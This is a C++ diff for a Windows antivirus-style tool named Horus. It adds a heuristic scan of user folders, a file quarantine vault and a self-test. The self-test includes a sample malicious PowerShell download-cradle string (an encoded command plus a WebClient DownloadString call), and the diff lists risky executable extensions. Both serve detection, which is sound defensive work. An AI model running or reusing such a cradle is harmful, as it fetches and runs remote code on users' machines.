@@ -4,6 +4,7 @@
 #include "horus/qr.h"
 #include "horus/fix.h"
 #include "horus/update.h"
+#include "horus/av.h"
 #include "../core/win/fix_win.h"
 #include "../core/win/image_win.h"
 #include "horus/core.h"
@@ -255,14 +256,13 @@ int main(int argc, char** argv) {
             const auto pack = horus::win::intel::loadCached();
             const auto info = horus::win::fileInfo(path);
             const std::string fname = u8(stdfs::path(wpath).filename().wstring());
-            std::string lowName = fname;
-            for (char& c : lowName) c = static_cast<char>(std::tolower(static_cast<unsigned char>(c)));
-            bool doubleExt = false;
-            for (const char* doc : {".pdf.", ".doc.", ".docx.", ".xls.", ".xlsx.", ".jpg.", ".jpeg.", ".png.", ".txt.", ".mp4."}) {
-                if (lowName.find(doc) != std::string::npos) {
-                    for (const char* ex : {".exe", ".scr", ".bat", ".cmd", ".vbs", ".js", ".ps1", ".com", ".pif", ".hta", ".msi"}) {
-                        if (lowName.size() >= std::strlen(ex) && lowName.compare(lowName.size() - std::strlen(ex), std::strlen(ex), ex) == 0) doubleExt = true;
-                    }
+            std::string bytes;
+            if (info.exists) {
+                std::ifstream in(wpath, std::ios::binary);
+                if (in) {
+                    bytes.resize(4 * 1024 * 1024);
+                    in.read(bytes.data(), static_cast<std::streamsize>(bytes.size()));
+                    bytes.resize(static_cast<size_t>(in.gcount()));
                 }
             }
             std::string lowHash = info.sha256;
@@ -270,11 +270,13 @@ int main(int argc, char** argv) {
             const bool knownMalware = !lowHash.empty() && pack.malwareSha256.count(lowHash) > 0;
             const bool fromWeb = GetFileAttributesW((wpath + L":Zone.Identifier").c_str()) != INVALID_FILE_ATTRIBUTES;
             const bool signedOk = (info.signature == "Valid");
-            const std::string verdict = knownMalware ? "danger" : (doubleExt || (info.exists && !signedOk)) ? "suspicious" : "clean";
+            const auto av = horus::av::analyze(fname, bytes, signedOk, knownMalware, fromWeb);
             nlohmann::json out = {
                 {"exists", info.exists}, {"path", path}, {"name", fname},
                 {"sha256", info.sha256}, {"signed", signedOk}, {"signer", info.signer},
-                {"knownMalware", knownMalware}, {"doubleExt", doubleExt}, {"fromWeb", fromWeb}, {"verdict", verdict}
+                {"knownMalware", knownMalware}, {"doubleExt", av.doubleExt}, {"fromWeb", fromWeb},
+                {"verdict", av.level}, {"score", av.score}, {"entropy", av.entropy},
+                {"formatCorrupt", av.formatCorrupt}, {"reasons", av.reasons}
             };
             const std::string text = out.dump();
             std::error_code ec;
@@ -282,6 +284,109 @@ int main(int argc, char** argv) {
             { std::ofstream o(appDir() / L"file_scan.json", std::ios::binary | std::ios::trunc); o << text; }
             std::printf("%s\n", text.c_str());
             return info.exists ? 0 : 1;
+        }
+        else if (std::strcmp(argv[i], "--quick-av") == 0) {
+            const auto pack = horus::win::intel::loadCached();
+            std::vector<stdfs::path> roots;
+            wchar_t prof[MAX_PATH] = {}, tmp[MAX_PATH] = {};
+            if (GetEnvironmentVariableW(L"USERPROFILE", prof, MAX_PATH) > 0) {
+                roots.push_back(stdfs::path(prof) / L"Downloads");
+                roots.push_back(stdfs::path(prof) / L"Desktop");
+            }
+            if (GetTempPathW(MAX_PATH, tmp) > 0) roots.push_back(stdfs::path(tmp));
+            int scanned = 0;
+            nlohmann::json hits = nlohmann::json::array();
+            for (const auto& dir : roots) {
+                std::error_code ec;
+                if (!stdfs::exists(dir, ec)) continue;
+                for (const auto& ent : stdfs::directory_iterator(dir, stdfs::directory_options::skip_permission_denied, ec)) {
+                    if (scanned >= 300) break;
+                    if (!ent.is_regular_file(ec)) continue;
+                    const auto fsize = ent.file_size(ec);
+                    if (ec || fsize == 0 || fsize > 8 * 1024 * 1024) continue;
+                    ++scanned;
+                    const std::wstring wp = ent.path().wstring();
+                    const std::string p = u8(wp);
+                    const std::string fn = u8(ent.path().filename().wstring());
+                    std::string bytes;
+                    std::ifstream in(wp, std::ios::binary);
+                    if (in) {
+                        bytes.resize(static_cast<size_t>(std::min<uintmax_t>(fsize, 1024 * 1024)));
+                        in.read(bytes.data(), static_cast<std::streamsize>(bytes.size()));
+                        bytes.resize(static_cast<size_t>(in.gcount()));
+                    }
+                    const bool fromWeb = GetFileAttributesW((wp + L":Zone.Identifier").c_str()) != INVALID_FILE_ATTRIBUTES;
+                    const auto pre = horus::av::analyze(fn, bytes, false, false, fromWeb);
+                    if (pre.score >= 30) {
+                        const auto info = horus::win::fileInfo(p);
+                        std::string lh = info.sha256;
+                        for (char& c : lh) c = static_cast<char>(std::tolower(static_cast<unsigned char>(c)));
+                        const bool km = !lh.empty() && pack.malwareSha256.count(lh) > 0;
+                        const auto av = horus::av::analyze(fn, bytes, info.signature == "Valid", km, fromWeb);
+                        if (av.level != "clean") {
+                            hits.push_back({{"name", fn}, {"path", p}, {"verdict", av.level}, {"score", av.score}, {"reasons", av.reasons}});
+                        }
+                    }
+                }
+            }
+            nlohmann::json out = {{"scanned", scanned}, {"threats", hits}};
+            const std::string text = out.dump();
+            std::error_code ec;
+            stdfs::create_directories(appDir(), ec);
+            { std::ofstream o(appDir() / L"av_scan.json", std::ios::binary | std::ios::trunc); o << text; }
+            std::printf("%s\n", text.c_str());
+            return 0;
+        }
+        else if (std::strcmp(argv[i], "--quarantine") == 0 && i + 1 < argc) {
+            const std::wstring wpath = warg(i + 1);
+            nlohmann::json res = {{"ok", false}};
+            std::error_code ec;
+            if (stdfs::exists(wpath, ec) && stdfs::is_regular_file(wpath, ec)) {
+                std::ifstream in(wpath, std::ios::binary);
+                std::string bytes((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
+                in.close();
+                const std::string id = std::to_string(static_cast<long long>(std::time(nullptr))) + "_" + std::to_string(GetTickCount64() & 0xFFFFu);
+                const std::string key = "horus_vault_" + id;
+                const std::string locked = horus::av::vaultTransform(bytes, key);
+                const auto qdir = appDir() / L"Quarantine";
+                stdfs::create_directories(qdir, ec);
+                const auto dest = qdir / (std::wstring(id.begin(), id.end()) + L".hqv");
+                { std::ofstream o(dest, std::ios::binary | std::ios::trunc); o.write(locked.data(), static_cast<std::streamsize>(locked.size())); }
+                if (stdfs::exists(dest, ec) && stdfs::remove(wpath, ec)) {
+                    nlohmann::json vault = nlohmann::json::array();
+                    try {
+                        std::ifstream vi(qdir / L"vault.json");
+                        if (vi) vault = nlohmann::json::parse(vi);
+                        if (!vault.is_array()) vault = nlohmann::json::array();
+                    } catch (...) { vault = nlohmann::json::array(); }
+                    vault.push_back({{"id", id}, {"origPath", u8(wpath)}, {"key", key}});
+                    { std::ofstream vo(qdir / L"vault.json", std::ios::binary | std::ios::trunc); vo << vault.dump(); }
+                    res["ok"] = true;
+                    res["id"] = id;
+                }
+            }
+            std::printf("%s\n", res.dump().c_str());
+            return res.value("ok", false) ? 0 : 1;
+        }
+        else if (std::strcmp(argv[i], "--self-test") == 0) {
+            // Safe Defense Self-Test: 4 completely benign offline checks verifying Horus detection & Quarantine Vault
+            int pass = 0, total = 4;
+            const auto t1 = horus::av::analyze("invoice.pdf.exe", "MZ" + std::string(70, '\0'), false, false, true);
+            if (t1.doubleExt && t1.level != "clean") ++pass;
+            const auto t2 = horus::av::analyze("sample.pdf", "CORRUPTED_HEADER_NOT_A_PDF_123456", false, false, false);
+            if (t2.formatCorrupt && t2.level != "clean") ++pass;
+            const auto t3 = horus::av::analyze("dropper.ps1", "powershell -EncodedCommand ZQBjAGgAbwA=; (New-Object Net.WebClient).DownloadString('http://x')", false, false, true);
+            if (t3.score >= 55) ++pass;
+            const std::string payload = "HORUS_BENIGN_VAULT_SELF_TEST_PAYLOAD";
+            const std::string locked = horus::av::vaultTransform(payload, "selftestkey123");
+            if (locked != payload && horus::av::vaultTransform(locked, "selftestkey123") == payload) ++pass;
+            nlohmann::json out = {{"passed", pass}, {"total", total}, {"ok", pass == total}};
+            const std::string text = out.dump();
+            std::error_code ec;
+            stdfs::create_directories(appDir(), ec);
+            { std::ofstream o(appDir() / L"selftest.json", std::ios::binary | std::ios::trunc); o << text; }
+            std::printf("%s\n", text.c_str());
+            return pass == total ? 0 : 1;
         }
         else if (std::strcmp(argv[i], "--kids") == 0) kidsMode = true;   // this is a child's PC: add kids mode's checks
         else if (std::strcmp(argv[i], "--usb-root") == 0 && i + 1 < argc) usbRoot = argv[++i];   // CI: a folder judged as if it were a flash drive
